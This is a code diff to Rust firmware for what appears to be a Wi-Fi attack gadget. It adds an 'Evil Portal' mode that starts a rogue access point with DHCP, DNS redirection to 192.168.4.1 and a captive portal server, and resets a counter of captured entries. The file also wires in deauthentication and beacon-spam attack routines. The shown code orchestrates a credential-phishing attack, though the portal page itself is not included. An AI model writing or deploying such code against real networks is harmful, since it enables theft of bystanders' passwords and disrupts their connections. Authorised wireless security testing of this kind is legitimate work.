@@ -6,9 +6,11 @@ use crate::{
     modules::wifi::{
         attacks::{run_beacon_spam, send_deauth_broadcast, send_deauth_targeted},
         dhcp::run_dhcp_server,
+        dns::run_dns_server,
         net::{WIFI_NET_RESOURCES, WifiMode, WifiNetSession},
         pcap,
         scan::{WIFI_ALL_CHANNELS, WIFI_PRIORITY_CHANNELS},
+        portal,
         webui::{WEBUI_CHANNEL, load_ap_config_from_sd, run_webui_server},
     },
     modules::wifi_sniffer::{WIFI_SNIFFER_QUEUE, WifiScanner},
@@ -216,6 +218,65 @@ pub async fn wifi_task(
                     }
                     Err(e) => {
                         println!("[wifi] SoftAP start error: {:?}", e);
+                    }
+                }
+            }
+            WifiCommand::StartEvilPortal => {
+                let ap_cfg = load_ap_config_from_sd().await;
+                PORTAL_CAPTURED_COUNT.store(0, Ordering::Relaxed);
+                match WifiNetSession::start_ap(
+                    wifi_ctrl,
+                    wifi.reborrow(),
+                    net_res,
+                    net_seed,
+                    ap_cfg.ssid.as_str(),
+                    ap_cfg.pass.as_str(),
+                    WEBUI_CHANNEL,
+                )
+                .await
+                {
+                    Ok(mut session) => {
+                        _active_mode = WifiMode::Ap;
+                        println!(
+                            "[wifi] Evil Portal SoftAP '{}' ch={} up (http://192.168.4.1)",
+                            ap_cfg.ssid.as_str(),
+                            WEBUI_CHANNEL
+                        );
+                        let _ = LED_COMMANDS.try_send(LedCommand::SetOverride(Rgb {
+                            r: 0,
+                            g: 220,
+                            b: 180,
+                        }));
+
+                        let stack = session.stack;
+                        let dhcp_fut = run_dhcp_server(stack);
+                        let dns_fut = run_dns_server(stack, [192, 168, 4, 1]);
+                        let portal_fut = portal::run_portal_server(stack, ap_cfg.ssid.as_str());
+                        let services = join3(dhcp_fut, dns_fut, portal_fut);
+                        match select(services, WIFI_COMMANDS.receive()).await {
+                            Either::First(_) => {}
+                            Either::Second(next) => match next {
+                                WifiCommand::Stop => {}
+                                other => pending_cmd = Some(other),
+                            },
+                        }
+
+                        session.stop().await;
+                        let _ = APP_EVENTS.try_send(AppEvent::WebUiStatus {
+                            running: false,
+                            clients: 0,
+                            requests: 0,
+                        });
+                        _active_mode = WifiMode::Idle;
+                        let _ = LED_COMMANDS.try_send(LedCommand::RestoreUser);
+                    }
+                    Err(e) => {
+                        println!("[wifi] Evil Portal start error: {:?}", e);
+                        let _ = APP_EVENTS.try_send(AppEvent::WebUiStatus {
+                            running: false,
+                            clients: 0,
+                            requests: 0,
+                        });
                     }
                 }
             }
